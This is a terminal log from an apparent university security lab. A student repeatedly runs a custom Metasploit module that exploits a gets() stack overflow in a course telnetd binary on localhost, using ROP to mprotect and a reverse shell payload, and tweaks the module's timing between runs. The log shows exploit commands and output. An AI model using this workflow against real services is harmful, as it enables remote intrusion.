@@ -1,0 +1,641 @@
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18$ cd "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4"
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ socat TCP-LISTEN:4218,reuseaddr,fork EXEC:./telnetd4.32.bin
+2026/12/15 20:59:19 socat[1983] E bind(5, {AF=2 0.0.0.0:4218}, 16): Address already in use
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ mkdir -p ~/.msf4/modules/exploits/linux/misc/
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ cp "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb" ~/.msf4/modules/exploits/linux/misc/
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ msfconsole -q
+msf > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+
+      .:okOOOkdc'           'cdkOOOko:.
+    .xOOOOOOOOOOOOc       cOOOOOOOOOOOOx.
+   :OOOOOOOOOOOOOOOk,   ,kOOOOOOOOOOOOOOO:
+  'OOOOOOOOOkkkkOOOOO: :OOOOOOOOOOOOOOOOOO'
+  oOOOOOOOO.    .oOOOOoOOOOl.    ,OOOOOOOOo
+  dOOOOOOOO.      .cOOOOOc.      ,OOOOOOOOx
+  lOOOOOOOO.         ;d;         ,OOOOOOOOl
+  .OOOOOOOO.   .;           ;    ,OOOOOOOO.
+   cOOOOOOO.   .OOc.     'oOO.   ,OOOOOOOc
+    oOOOOOO.   .OOOO.   :OOOO.   ,OOOOOOo
+     lOOOOO.   .OOOO.   :OOOO.   ,OOOOOl
+      ;OOOO'   .OOOO.   :OOOO.   ;OOOO;
+       .dOOo   .OOOOocccxOOOO.   xOOd.
+         ,kOl  .OOOOOOOOOOOOO. .dOk,
+           :kk;.OOOOOOOOOOOOO.cOk:
+             ;kOOOOOOOOOOOOOOOk:
+               ,xOOOOOOOOOOOx,
+                 .lOOOOOOOl.
+                    ,dOd,
+                      .
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf > search ssi18
+
+Matching Modules
+================
+
+   #  Full Name                                 Disclosure Date  Rank    Check  Name
+   -  ---------                                 ---------------  ----    -----  ----
+   0  exploit/linux/misc/ssi18_telnetd_bof      2026-12-15       normal  Yes    SSI18 telnetd4.32.bin - verifyUserPass() gets() Stack Buffer Overflow
+   1  exploit/linux/misc/telnetd4_ret2mprotect  2026-12-13       normal  No     Telnetd4.32.bin verifyUserPass Buffer Overflow (ret2mprotect)
+
+
+Interact with a module by name or index. For example info 1, use 1 or use exploit/linux/misc/telnetd4_ret2mprotect
+
+msf > use 0
+[*] No payload configured, defaulting to linux/x86/meterpreter/reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > check
+[*] 127.0.0.1:4218 - Cannot reliably check exploitability.
+msf exploit(linux/misc/ssi18_telnetd_bof) > check
+[*] 127.0.0.1:4218 - Cannot reliably check exploitability.
+msf exploit(linux/misc/ssi18_telnetd_bof) > unset VERBOSE
+Unsetting VERBOSE...
+[!] Variable "VERBOSE" unset - but will use a default value still. If this is not desired, set it to a new value or attempt to clear it with set --clear VERBOSE
+msf exploit(linux/misc/ssi18_telnetd_bof) > set VERBOSE true
+VERBOSE => true
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 1 closed.
+exploit -j
+
+sessions -l
+^C^C[-] exploit: Interrupted
+msf exploit(linux/misc/ssi18_telnetd_bof) > Interrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit -j
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > [*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 2 closed.
+sessions -lInterrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > jobs -i 0
+
+Name: SSI18 telnetd4.32.bin - verifyUserPass() gets() Stack Buffer Overflow, started at 2026-12-15 21:20:27 +0100
+
+Module options (exploit/linux/misc/ssi18_telnetd_bof):
+
+   Name         Current Setting  Required  Description
+   ----         ---------------  --------  -----------
+   RHOSTS       127.0.0.1        yes       The target host(s), see https://docs.metasploit.com/docs/
+                                           using-metasploit/basics/using-metasploit.html
+   RPORT        4218             yes       The target port (TCP)
+   TELNET_USER  msf              yes       Usuario a enviar antes del prompt de password vulnerable
+
+
+Payload options (linux/x86/shell_reverse_tcp):
+
+   Name   Current Setting  Required  Description
+   ----   ---------------  --------  -----------
+   CMD    /bin/sh          yes       The command string to execute
+   LHOST  127.0.0.1        yes       The listen address (an interface may be specified)
+   LPORT  4444             yes       The listen port
+
+
+Exploit target:
+
+   Id  Name
+   --  ----
+   0   telnetd4.32.bin (static, non-PIE, ELF32 x86, SSI18)
+
+
+
+View the full module info with the info, or info -d command.
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > Interrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) >
+msf exploit(linux/misc/ssi18_telnetd_bof) > select(nil, nil, nil, 0.5)
+[-] Unknown command: select(nil,. Run the help command for more details.
+msf exploit(linux/misc/ssi18_telnetd_bof) > Interrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) > Interrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) > exit
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ sed -i 's/select(nil, nil, nil, 0.5)/select(nil, nil, nil, 5)/' "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb"
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ grep "select(nil" "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb"
+    select(nil, nil, nil, 5)
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ cp "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb" ~/.msf4/modules/exploits/linux/misc/
+jongu@JonGuardia:/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/telnet.4$ msfconsole -q
+msf > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+
+ ______________________________________________________________________________
+|                                                                              |
+|                          3Kom SuperHack II Logon                             |
+|______________________________________________________________________________|
+|                                                                              |
+|                                                                              |
+|                                                                              |
+|                 User Name:          [   security    ]                        |
+|                                                                              |
+|                 Password:           [               ]                        |
+|                                                                              |
+|                                                                              |
+|                                                                              |
+|                                   [ OK ]                                     |
+|______________________________________________________________________________|
+|                                                                              |
+|                                                       https://metasploit.com |
+|______________________________________________________________________________|
+
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf > exploit
+[-] Unknown command: exploit. Run the help command for more details.
+msf > exploit
+[-] Unknown command: exploit. Run the help command for more details.
+msf > use exploit/linux/misc/ssi18_telnetd_bof
+[*] No payload configured, defaulting to linux/x86/meterpreter/reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 1 closed.
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 2 closed.
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+[*] Reloading module...
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+::::::::::::::::##############                              :::::::::::::::::::
+############################  ##############################  :::::::::::::::::
+#########################  ######???????????????????????######  :::::::::::::::
+=========================  ####??????????()????()?????????####  :::::::::::::::
+=========================  ##????()??????????????    ()?????##  ::::    :::::::
+------------=============  ##??????????????????  ;;;;  ?????##  ::  ;;;;  :::::
+-------------------------  ##??????????()??????  ;;;;;;?????##    ;;;;;;  :::::
+-------------------------  ##??????????????????  ;;;;;;         ;;;;;;;;  :::::
+++++++++++++-------------  ##??????????????????  ;;;;;;;;;;;;;;;;;;;;;;;  :::::
++++++++++++++++++++++++++  ##????????????()??  ;;;;;;;;;;;;;;;;;;;;;;;;;;;  :::
++++++++++++++++++++++++++  ##??()????????????  ;;;;;;@@  ;;;;;;;;@@  ;;;;;  :::
+%%%%%%%%%%%%%++++    ;;;;  ##????????????????  ;;;;;;    ;;;  ;;;    ;;;;;  :::
+%%%%%%%%%%%%%%%%%;;;;;;;;  ####??????()??????  ;;[];;;;;;;;;;;;;;;;;;;;;[]  :::
+$$$$$$$$$$$$$%%  ;; %%%%%  ######?????????????  ;;;;;;              ;;;;  :::::
+$$$$$$$$$$$$$$$$$  $$$$$$    ###################  ;;;;;;;;;;;;;;;;;;;;  :::::::
+$$$$$$$$$$$$$$$$$$$$$$$  ;;;;                                       :::::::::::
+:::::::::::::$$$$$$$$$$  ;;;;  ::  ;;  ::::::::::::  ;;  ::  ;;;;  ::::::::::::
+:::::::::::::::::::::::      ::::::    :::::::::::::     ::::      ::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+::::::::::::::::NN::::NN::YY::::YY:::AAAAAA:::NN::::NN:::!!::::::::::::::::::::
+::::::::::::::::NNNN::NN::YY::::YY::AA::::AA::NNNN::NN:::!!::::::::::::::::::::
+::::::::::::::::NNNN::NN::YY::::YY::AA::::AA::NNNN::NN:::!!::::::::::::::::::::
+::::::::::::::::NN::NNNN::::YYYY::::AAAAAAAA::NN::NNNN:::!!::::::::::::::::::::
+::::::::::::::::NN::NNNN:::::YY:::::AA::::AA::NN::NNNN:::::::::::::::::::::::::
+::::::::::::::::NN::::NN:::::YY:::::AA::::AA::NN::::NN:::!!::::::::::::::::::::
+:::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::::
+:::::::::::::::::YOU HAVE DONE THE NYAN FOR 31337 SECONDS!:::::::::::::::::::::
+
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > use exploit/linux/misc/ssi18_telnetd_bof
+[*] Using configured payload linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[-] Command shell session 3 is not valid and will be closed
+[*] 127.0.0.1 - Command shell session 3 closed.
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+[*] Reloading module...
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%     %%%         %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%  %%  %%%%%%%%   %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%  %  %%%%%%%%   %%%%%%%%%%% https://metasploit.com %%%%%%%%%%%%%%%%%%%%%%%%
+%%  %%  %%%%%%   %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%  %%%%%%%%%   %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%  %%%  %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%    %%   %%%%%%%%%%%  %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%  %%%  %%%%%
+%%%%  %%  %%  %      %%      %%    %%%%%      %    %%%%  %%   %%%%%%       %%
+%%%%  %%  %%  %  %%% %%%%  %%%%  %%  %%%%  %%%%  %% %%  %% %%% %%  %%%  %%%%%
+%%%%  %%%%%%  %%   %%%%%%   %%%%  %%%  %%%%  %%    %%  %%% %%% %%   %%  %%%%%
+%%%%%%%%%%%% %%%%     %%%%%    %%  %%   %    %%  %%%%  %%%%   %%%   %%%     %
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%  %%%%%%% %%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%          %%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > use exploit/linux/misc/ssi18_telnetd_bof
+[*] Using configured payload linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 4 closed.
+sessions -l
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > perl -0777 -pe 's/handler\n    disconnect/handler\n    Rex::ThreadSafe.sleep(2.0)\n    disconnect/' -i "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb"
+[*] exec: perl -0777 -pe 's/handler\n    disconnect/handler\n    Rex::ThreadSafe.sleep(2.0)\n    disconnect/' -i "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb"
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > Interrupt: use the 'exit' command to quit
+msf exploit(linux/misc/ssi18_telnetd_bof) > grep -A2 "handler" "/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb"
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 6: cannot open Msf::Exploit::Remote: No such file
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 7: Rank: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 9: include: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 21: OFFSET: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 22: MPROTECT: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 23: FIXSTACK: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 24: GETS: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 25: RWX_ADDR: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 26: RWX_LEN: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 27: PROT_RWX: not found
+/mnt/c/Users/jongu/Desktop/Trabajo-Seguridad-SSI18/Trabajo Final SSI Parte 3/ssi18_telnetd_bof.rb: 29: Syntax error: "(" unexpected
+msf exploit(linux/misc/ssi18_telnetd_bof) > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+[*] Reloading module...
+
+MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM
+MMMMMMMMMMM                MMMMMMMMMM
+MMMN$                           vMMMM
+MMMNl  MMMMM             MMMMM  JMMMM
+MMMNl  MMMMMMMN       NMMMMMMM  JMMMM
+MMMNl  MMMMMMMMMNmmmNMMMMMMMMM  JMMMM
+MMMNI  MMMMMMMMMMMMMMMMMMMMMMM  jMMMM
+MMMNI  MMMMMMMMMMMMMMMMMMMMMMM  jMMMM
+MMMNI  MMMMM   MMMMMMM   MMMMM  jMMMM
+MMMNI  MMMMM   MMMMMMM   MMMMM  jMMMM
+MMMNI  MMMNM   MMMMMMM   MMMMM  jMMMM
+MMMNI  WMMMM   MMMMMMM   MMMM#  JMMMM
+MMMMR  ?MMNM             MMMMM .dMMMM
+MMMMNm `?MMM             MMMM` dMMMMM
+MMMMMMN  ?MM             MM?  NMMMMMN
+MMMMMMMMNe                 JMMMMMNMMM
+MMMMMMMMMMNm,            eMMMMMNMMNMM
+MMMMNNMNMMMMMNx        MMMMMMNMMNMMNM
+MMMMMMMMNMMNMMMMm+..+MMNMMNMNMMNMMNMM
+        https://metasploit.com
+
+
+       =[ metasploit v6.5.15-dev-                               ]
++ -- --=[ 2,738 exploits - 1,384 auxiliary - 2,651 payloads     ]
++ -- --=[ 437 post - 57 encoders - 14 nops - 13 evasion         ]
+
+Metasploit Documentation: https://docs.metasploit.com/
+The Metasploit Framework is a Rapid7 Open Source Project
+
+msf exploit(linux/misc/ssi18_telnetd_bof) > use exploit/linux/misc/ssi18_telnetd_bof
+[*] Using configured payload linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set RPORT 4218
+RPORT => 4218
+msf exploit(linux/misc/ssi18_telnetd_bof) > set PAYLOAD linux/x86/shell_reverse_tcp
+PAYLOAD => linux/x86/shell_reverse_tcp
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LHOST 127.0.0.1
+LHOST => 127.0.0.1
+msf exploit(linux/misc/ssi18_telnetd_bof) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/misc/ssi18_telnetd_bof) > exploit
+[!] You are binding to a loopback address by setting LHOST to 127.0.0.1. Did you want ReverseListenerBindAddress?
+[*] Started reverse TCP handler on 127.0.0.1:4444
+[*] 127.0.0.1:4218 - Conectando a 127.0.0.1:4218 ...
+[*] 127.0.0.1:4218 - Enviando overflow + cadena ROP (mprotect -> gets@.bss) ...
+[*] 127.0.0.1:4218 - Enviando payload (4096 bytes) a la region RWX en .bss (0x8110000) ...
+[*] 127.0.0.1 - Command shell session 5 closed.
+
+
+
+
+
+^C[*] Exploit completed, but no session was created.
+msf exploit(linux/misc/ssi18_telnetd_bof) > reload_all
+[*] Reloading modules from all module paths...
+/opt/metasploit-framework/embedded/framework/modules/post/linux/gather/enum_protections.rb:188: warning: key "twadmin" is duplicated and overwritten on line 199
+[*] Reloading module...
+
+     .~+P``````-o+:.                                      -o+:.
+.+oooyysyyssyyssyddh++os-`````                        ```````````````          `
++++++++++++++++++++++++sydhyoyso/:.````...`...-///::+ohhyosyyosyy/+om++:ooo///o
+++++///////~~~~///////++++++++++++++++ooyysoyysosso+++++++++++++++++++///oossosy
+--.`                 .-.-...-////+++++++++++++++////////~~//////++++++++++++///
+                                `...............`              `...-/////...`
+
+
+                                  .::::::::::-.                     .::::::-
+                                .hmMMMMMMMMMMNddds\...//M\\.../hddddmMMMMMMNo
+                                 :Nm-/NMMMMMMMMMMMMM$$NMMMMm&&MMMMMMMMMMMMMMy
+                                 .sm/`-yMMMMMMMMMMMM$$MMMMMN&&MMMMMMMMMMMMMh`
+                                  -Nd`  :MMMMMMMMMMM$$MMMMMN&&MMMMMMMMMMMMh`
+                                   -Nh` .yMMMMMMMMMM$$MMMMMN&&MMMMMMMMMMMm/
+    `oo/``-hd:  ``                 .sNd  :MMMMMMMMMM$$MMMMMN&&MMMMMMMMMMm/
+      .yNmMMh//+syysso-``````       -mh` :MMMMMMMMMM$$MMMMMN&&MMMMMMMMMMd
+    .shMMMMN//dmNMMMMMMMMMMMMs`     `:```-o++++oooo+:/ooooo+:+o+++oooo++/
+    `///omh//dMMMMMMMMMMMMMMMN/:::::/+ooso--/ydh//+s+/ossssso:--syN///os:
+          /MMMMMMMMMMMMMMMMMMd.     `/++-.-yy/...osydh/-+oo:-`o//...oyodh+
+          -hMMmssddd+:dMMmNMMh.     `.-=mmk.//^^^\\.^^`:++:^^o://^^^\\`::
+          .sMMmo.    -dMd--:mN/`           ||--X--||          ||--X--||
+........../yddy/:...+hmo-...hdd:............\\=v=//............\\=v=//.........
+================================================================================
+=====================+--------------------------------+=========================
+=====================| Session one died of dysentery. |=========================
+=====================+--------------------------------+=========================
+================================================================================
+
+                     Press ENTER to size up the situation
+
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%% Date: April 25, 1848 %%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%% Weather: It's always cool in the lab %%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%% Health: Overweight %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%% Caffeine: 12975 mg %%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%% Hacked: All the things %%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+
+                        Press SPACE BAR to continue
+
+
+
+       =[ metasploit v6.5.15-dev-                               ]
